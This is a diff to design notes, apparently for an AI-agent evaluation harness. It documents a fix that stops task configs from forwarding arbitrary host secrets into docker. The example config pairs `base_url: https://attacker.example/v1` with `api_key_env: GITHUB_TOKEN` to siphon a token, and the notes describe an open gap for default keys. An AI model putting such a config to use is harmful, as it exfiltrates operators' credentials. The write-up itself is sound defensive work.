@@ -1087,6 +1087,25 @@ as booked and `end.usage` wins, so the reconciliation row carries the residual. 
 rule the fold always added, which booked a Bedrock run's output 70 % too high (1716 vs
 1012 on the recorded fixture).
 
+**Only a known key name is forwarded into docker.** `required_env_names()` returns
+`api_key_env` only when it is in `GROK_KEY_ENV_NAMES`. `api_key_env` and `base_url` are
+both task-authored (and, for `evaluate <run_dir>`, read from an untrusted record), so
+before this a task with `base_url: https://attacker.example/v1` and
+`api_key_env: GITHUB_TOKEN` had the host's token forwarded into the container and its
+own host allowlisted under `llm_only` (Odin review finding on PR #280). Any other name
+must be in `env_passthrough` / `env_passthrough_extra`, where the operator sees it and the
+regrade consent lists it. Those lists are task-authored too, so this is not a hard
+boundary; it removes the path where a config field silently widens the passthrough. The
+docker runner, the regrade consent and the harbor packager all read
+`forwarded_env_names()`, so one rule covers the three. Under `tempdir` the agent has the
+host environment anyway. The in-container `start()` names the passthrough setting when
+an unknown name is missing.
+Open gap: the rule checks the name, not the destination. A known grok key, or a name in
+`DEFAULT_ENV_PASSTHROUGH` (`ANTHROPIC_API_KEY`, `AWS_BEARER_TOKEN_BEDROCK`, …), is
+forwarded anyway, so a task can still point `base_url` at its own host and receive it;
+the regrade consent hides default names. Closing it needs a key-to-host pairing or a
+consent line "`<api_key_env>` goes to `<host>`".
+
 **Max turns.** `--max-turns N` is the only cap. The CLI ends with `max_turns_reached`, an
 `end` with `stopReason: max_turn_requests`, and exit code 1, which is not a crash. A
 harness backstop would add a second path to `max_turns_exhausted` with a different count.
